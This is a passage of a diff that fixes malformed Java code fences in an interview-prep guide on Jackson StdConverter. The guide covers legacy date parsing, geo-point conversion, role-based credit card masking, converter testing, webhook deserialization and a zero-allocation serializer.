   - Create a reusable `StringSanitizingConverter`:
-    ```java`
+    ```java
     public class StringSanitizingConverter extends StdConverter<String, String> {
         @Override
         public String convert(String value) {
@@ -1408,7 +1408,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** An upstream legacy partner sends timestamps in a non-standard format (`"11-SEP-2024 14:30:00.000"`). How do you deserialize this cleanly into `java.time.Instant` on a specific field without altering the global `ObjectMapper` date format?
 - **Interviewer Evaluation:** Evaluates handling heterogeneous API formats, thread-safe date parsing using `DateTimeFormatter`, and targeted converter binding.
 - **Standout Technical Answer:**
-  ```java`
+  ```java
   public class LegacyDateToInstantConverter extends StdConverter<String, Instant> {
       private static final DateTimeFormatter FORMATTER = DateTimeFormatter
           .ofPattern("dd-MMM-yyyy HH:mm:ss.SSS")
@@ -1437,7 +1437,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** A mobile client requires geospatial coordinates to be transmitted as a single compact comma-separated string (`"coordinates": "37.7749,-122.4194"`), but your Java domain model requires `record GeoPoint(double latitude, double longitude)`. How do you solve this with paired converters?
 - **Interviewer Evaluation:** Evaluates flattening/unflattening data contracts, payload minimization for mobile networks, and parsing validation.
 - **Standout Technical Answer:**
-  ```java`
+  ```java
   public class GeoPointToStringConverter extends StdConverter<GeoPoint, String> {
       @Override
       public String convert(GeoPoint point) {
@@ -1474,7 +1474,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** How do you implement a `StdConverter<String, String>` that masks credit card numbers for regular users but reveals plaintext for users with `ROLE_ADMIN`, using Spring Security context?
 - **Interviewer Evaluation:** Dynamic serialization, runtime contextual evaluation, and integrating security principals into the serialization pipeline.
 - **Standout Technical Answer:**
-  ```java`
+  ```java
   public class RoleAwareCreditCardMaskConverter extends StdConverter<String, String> {
       @Override
       public String convert(String cardNumber) {
@@ -1502,7 +1502,7 @@ ObjectMapper mapper = JsonMapper.builder()
 - **Standout Technical Answer:**
   - To register a `Converter<IN, OUT>` globally across an `ObjectMapper`:
     Wrap the converter in a **`StdDelegatingSerializer`** and add it to a **`SimpleModule`**:
-  ```java`
+  ```java
   @Configuration
   public class JacksonGlobalConverterConfig {
 
@@ -1529,7 +1529,7 @@ ObjectMapper mapper = JsonMapper.builder()
 - **Standout Technical Answer:**
   - Because `StdConverter<IN, OUT>` contains pure Java logic in its `convert()` method, it can be tested directly with JUnit 5 and Mockito in milliseconds without loading Spring.
   - Test both the direct `convert()` method and its behavior through a standalone lightweight `ObjectMapper`:
-  ```java`
+  ```java
   @ExtendWith(MockitoExtension.class)
   class DynamicCurrencyConverterTest {
 
@@ -1582,7 +1582,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** Upstream webhook providers send event payloads where the event type and schema evolve unpredictably, making rigid `@JsonSubTypes` schemas unmaintainable. How do you deserialize dynamically using a Jackson Converter?
 - **Interviewer Evaluation:** Assesses handling loose contracts, schema-less JSON payloads, and combining Tree Model (`JsonNode`) with high-level converters.
 - **Standout Technical Answer:**
-  ```java`
+  ```java
   public class WebhookEventConverter extends StdConverter<JsonNode, WebhookEvent> {
       @Override
       public WebhookEvent convert(JsonNode node) {
@@ -1628,7 +1628,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** How do you deserialize a complex JSON structure like `{"EUR_USD": [" 1.08 ", " 1.09 "]}` into a `Map<CurrencyPair, List<BigDecimal>>` with key parsing and element-level string-to-BigDecimal conversion?
 - **Interviewer Evaluation:** Evaluates combining multiple Jackson extension points (`KeyDeserializer` for map keys, `contentConverter` for map values/lists).
 - **Standout Technical Answer:**
-  ```java`
+  ```java
   public class CurrencyPairKeyDeserializer extends KeyDeserializer {
       @Override
       public Object deserializeKey(String key, DeserializationContext ctxt) {
@@ -1658,7 +1658,7 @@ ObjectMapper mapper = JsonMapper.builder()
 - **Standout Technical Answer:**
   - **Crucial Rule**: Never store tenant state in converter instance fields! Jackson shares converter instances across concurrent worker threads.
   - Retrieve tenant metadata dynamically from a thread-safe context (e.g. `TenantContextHolder` backed by `ThreadLocal` or `ScopedValue` in Java 21):
-  ```java`
+  ```java
   public class TenantAwareDecimalConverter extends StdConverter<BigDecimal, String> {
       @Override
       public String convert(BigDecimal value) {
@@ -1676,7 +1676,7 @@ ObjectMapper mapper = JsonMapper.builder()
 **Question:** Under an extreme performance audit, your team is asked to rewrite a `StdConverter<Money, Long>` into a zero-allocation `JsonSerializer<Money>`. Show the code and explain why it eliminates GC pauses.
 - **Interviewer Evaluation:** Low-level Jackson streaming API, direct buffer writes, avoiding boxing and intermediate DTO object creation.
 - **Standout Technical Answer:**
-  ```java`
+  ```java
   public class ZeroAllocationMoneySerializer extends JsonSerializer<Money> {
       @Override
       public void serialize(Money money, JsonGenerator gen, SerializerProvider serializers) throws IOException {
